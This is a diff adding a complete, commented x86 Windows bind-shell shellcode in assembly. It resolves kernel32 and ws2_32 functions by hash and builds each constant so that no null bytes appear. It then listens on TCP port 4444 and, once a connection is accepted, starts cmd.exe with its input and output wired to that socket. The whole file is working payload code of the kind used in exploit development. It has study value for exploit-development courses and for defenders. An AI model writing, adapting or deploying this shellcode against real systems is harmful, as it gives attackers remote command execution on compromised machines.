@@ -1,0 +1,226 @@
+start:
+  mov ebp, esp                  ; Prepare new stack frame
+  add esp, 0xfffffdf0           ; instead of "sub esp, 0x210" we use add with negative offset to avoid nullbytes, 0xfffff9f0 
+  
+find_kernel32:
+  xor ecx, ecx
+  mov esi, fs:[ecx + 0x30]      ; ESI = PEB
+  mov esi, [esi + 0xc]          ; ESI = PEB->Ldr
+  mov esi, [esi + 0x1c]         ; ESI = PEB->Ldr.InInitOrder
+
+next_module:
+  mov ebx, [esi + 0x8]          ; EBX = InInitOrder[X].base_address
+  mov edi, [esi + 0x20]         ; EDI = InInitOrder[X].module_name
+  mov esi, [esi]                ; ESI = InInitOrder.Flink (next)
+  cmp [edi + 12*2], cx          ; (Unicode) Check if module_name[12] equals zero, this means that the module name is 11 chars long (kernel32.dll)
+  jne next_module               ; If not move to the next entry
+
+find_sc_func:
+  jmp find_sc_func_bnc          ; Short jump
+
+find_sc_func_ret:
+  pop esi                       ; POP the return address (find_func's address) from the stack
+  mov [ebp + 0x04], esi         ; Save find_func address for later usage
+  jmp resolve_symbols_kernel32  ;
+
+find_sc_func_bnc:
+  call find_sc_func_ret         ; Relative call with negative offset, this will push find_func address to the stack
+
+
+find_func:
+  pushad                        ; Save all registers, kernel32.dll will be at EBX 
+  mov eax, [ebx + 0x3c]         ; Offset to the PE signature
+  mov edi, [ebx + eax + 0x78]   ; RVA of export table, PE->OptionalHeader->DataDirectory
+  add edi, ebx                  ; Address of export table 
+  mov ecx, [edi + 0x18]         ; Number of Names
+  mov eax, [edi + 0x20]         ; RVA of AddressOfNames
+  add eax, ebx                  ; Address of AddressOfNames array
+  mov [ebp - 4], eax            ; Save the above address for later
+
+find_func_loop:
+  jecxz find_func_end           ; Jump to end if ECX == 0
+  dec ecx                       ; Decrement the names counter
+  mov eax, [ebp - 4]            ; Restore the VMA of AddressOfNames
+  mov esi, [eax + ecx * 4]      ; Get the RVA of the symbol name
+  add esi, ebx                  ; Get the VMA of the symbol name
+
+compute_hash:
+  xor eax, eax                  ; Clear EAX
+  cdq                           ; Clear EDX (cdq = sign-extend the value in the EAX register into the EDX:EAX pair, in this case effectively zeoring EDX)
+  cld                           ; Clear direction register
+
+compute_hash_again:
+  lodsb                         ; Load the next byte of ESI into al
+  test al, al                   ; Check for null terminator
+  jz compute_hash_end           ; Jump to the end
+  ror edx, 0x0d                 ; Rotate EDX 13 bites to the right
+  add edx, eax                  ; Add the new byte to the accumolator
+  jmp compute_hash_again        ; Next iteration 
+
+compute_hash_end:
+
+find_func_compare:
+  cmp edx, [esp + 0x24]         ; Compare the hashed API with the one we supplied
+  jnz find_func_loop            ; If there is no match move to the next API
+  mov edx, [edi + 0x24]         ; RVA of AddressOfNameOrdinals
+  add edx, ebx                  ; VMA of AddressOfNameOrdinals
+  mov cx, [edx + 2*ecx]         ; Get the function ordinal
+  mov edx, [edi + 0x1c]         ; RVA of AddressOfFunctions
+  add edx, ebx                  ; VMA of AddressOfFunctions
+  mov eax, [edx + 4*ecx]        ; Get the function RVA
+  add eax, ebx                  ; Get the function VMA
+  mov [esp + 0x1c], eax         ; Save the address to stack version of EAX (from pushad)
+
+
+find_func_end:
+  popad
+  ret
+
+resolve_symbols_kernel32:
+  push 0x73e2d87e               ; Push "ExitProcess" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x10], eax         ; Save the address of ExitProcess for later
+  push 0xec0e4e8e               ; Push "LoadLiraryA" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x14], eax         ; Save the address of LoadLibraryA
+  push 0x16b3fe72               ; Push "CreateProcessA" hash to the stack
+  call dword ptr [ebp + 0x04]   ; Call find_func
+  mov [ebp + 0x18], eax         ; Save the address of CreateProcessA
+
+load_ws2_32:
+  xor ecx, ecx                  ; 
+  mov cx, 0x6c6c                ; 
+  push ecx                      ; 'll\0\0' in ECX
+  push 0x642e3233               ; 32.d
+  push 0x5f327377               ; ws2_
+  push esp                      ; Pointer to ws2_32.dll
+  call dword ptr [ebp + 0x14]   ; Call LoadLibraryA
+
+resolve_ws2_32_symbols:
+  mov ebx, eax                  ; Base of ws2_32.dll
+  push 0x3bfcedcb               ; WSAStartup
+  call dword ptr [ebp + 0x04]   ; call find_func
+  mov [ebp + 0x1c], eax         ; Save the address of WSAStartup
+  push 0xadf509d9               ; WSASocketA
+  call dword ptr [ebp + 0x04]   ; call find_func
+  mov [ebp + 0x20], eax         ; Save the address of WSASocketA
+  push 0xc7701aa4               ; bind
+  call dword ptr [ebp + 0x04]   ; call find_func
+  mov [ebp + 0x24], eax         ; Save the address of bind
+  push 0xe92eada4               ; listen
+  call dword ptr [ebp + 0x04]   ; call find_func
+  mov [ebp + 0x28], eax         ; Save the address of listen
+  push 0x498649e5               ; accept
+  call dword ptr [ebp + 0x04]   ; call find_func
+  mov [ebp + 0x2c], eax         ; Save the address of accept
+
+
+call_wsastartup:
+  mov eax, esp                  ; Save ESP to EAX
+  mov cx, 0x590                 ; How many bytes will be "reserved" to the temp buffer bellow ESP
+  sub eax, ecx                  ; Reserve temoporary buffer for LPWSADATA
+  push eax                      ; Pointer to the buffer
+  xor eax, eax                  ;
+  mov ax, 0x0202                ; WSAStartup version argument
+  push eax                      ;
+  call dword ptr [ebp + 0x1c]   ; Call WSAStartup
+
+call_wsasocket:
+  xor eax, eax                  ;
+  push eax                      ; dwFlags = 0
+  push eax                      ; Group = 0
+  push eax                      ; lpProtocolInfo = 0
+  push 0x06                     ; protocol = 6 = IPPROTO_TCP
+  push 0x01                     ; type = 1 = SOCK_STREAM
+  push 0x02                     ; address_family = 2 = AF_INET
+  call dword ptr [ebp + 0x20]   ; call WSASocketA
+
+prepare_bind:
+  xor edx, edx
+  mov esi, eax                  ; Save the socket handle to ESI
+  ; prepare sockaddr_in on the stack (16 bytes)
+  push edx                      ; sin_zero[4]
+  push edx                      ; sin_zero[8]
+  ; push sin_addr (4 bytes)  -> in this case 0.0.0.0
+  push edx
+  ; push family+port (4 bytes): bytes -> [family(2)] [port(2)] = 02 00 11 5C
+  mov dx, 0x5c11                ; EDX = 0x00005c11 - port 4444
+  shl edx, 0x10                 ; EDX = 0x5c110000 - shift EDX left by 16 bits (2 bytes) so we can add the family without introducing nullbytes
+  add dx, 0x02                  ; EDX = 0x5c110002
+  push edx                      ; bytes[0..3] = 02 00 11 5C
+  mov edi, esp                  ; Save a pointer to the sockaddr_in struct
+  
+bind_socket:
+  push 0x10                     ; namelen
+  push edi                      ; sockaddr
+  push esi                      ; socket handle
+  call dword ptr [ebp + 0x24]   ; call bind
+
+start_listen:
+  push eax                      ; backlog = 0
+  push esi                      ; socket handle
+  call dword ptr [ebp + 0x28]   ; call listen
+
+accept_con:
+  push eax                      ; addrlen, EAX = 0
+  push eax                      ; sockaddr = 0
+  push esi                      ; socket handle
+  call dword ptr [ebp + 0x2c]   ; call accept
+  mov esi, eax                  ; Save the new socket for an accepted connection
+
+; Prepare the STARTUPINFO for CreateProcessA
+create_startupinfo:
+  ;int3
+  xor edx, edx
+  push esi                      ; STARTUPINFO->hStdError = socket handle
+  push esi                      ; STARTUPINFO->hStdOutput = socket handle
+  push esi                      ; STARTUPINFO->hStdInput = socket handle
+  push edx                      ; STARTUPINFO->lpReserved2 = 0
+  push edx                      ; STARTUPINFO->cbReserved2,wShowWindow = 0
+  sub edx, 0xfffffeff           ; round EDX to 101, to avoid nullbytes
+  dec edx                       ; EDX = 100
+  push edx                      ; STARTUPINFO->dwFlags = STARTF_USESTDHANDLES = 0x100
+  xor edx, edx                  ; EDX = 0
+  push edx                      ; STARTUPINFO->dwFillAttribute
+  push edx                      ; STARTUPINFO->dwYCountChars
+  push edx                      ; STARTUPINFO->dwXCountChars
+  push edx                      ; STARTUPINFO->dwYSize
+  push edx                      ; STARTUPINFO->dwXSize
+  push edx                      ; STARTUPINFO->dwY
+  push edx                      ; STARTUPINFO->dwX
+  push edx                      ; STARTUPINFO->lpTitle
+  push edx                      ; STARTUPINFO->lpDesktop
+  push edx                      ; STARTUPINFO->lpReserved
+  push 0x44                     ; STARTUPINFO->cb = 68 bytes
+  mov ebx, esp                  ; Pointer to STARTUPINFO
+
+
+call_create_proc:
+  xor ecx, ecx
+  push 0x61657865               ; exea
+  sub dword ptr [esp + 0x3], 0x61 ; remote the trailing a
+  push 0x2e646d63               ; cmd.
+  mov edi, esp                  ; Save pointer to: cmd.exe
+  mov eax, esp                  ; Save ESP to EAX, so we can create a temp buffer
+  mov cx, 0x390                 ; 256 bytes, possibly first "xor ecx, ecx"
+  sub eax, ecx                  ; Temp buffer space
+  push eax                      ; LPPROCESS_INFORMATION
+  push ebx                      ; STARTUPINFO
+  push edx                      ; lpCurrentDirectory - EDX = 0
+  push edx                      ; lpEnvironment - EDX = 0
+  push edx                      ; dwCreationFlags - EDX = 0
+  inc edx                       ; EDX = 1
+  push edx                      ; bInheritHandles - EDX = 1 (true)
+  dec edx                       ;
+  push edx                      ; lpThreadAttributes - EDX = 0
+  push edx                      ; lpProcessAttributes - EDX = 0
+  push edi                      ; lpCommandLine - cmd.exe
+  push edx                      ; lpApplicationName - EDX = 0
+  call dword ptr [ebp + 0x18]   ; Call CreateProcessA
+
+
+exit_process:
+  xor ecx, ecx                  ; Zero out ecx
+  push ecx                      ; exit code
+  push 0xffffffff               ; process handle
+  call dword ptr [ebp + 0x10]   ; Call ExitProcess
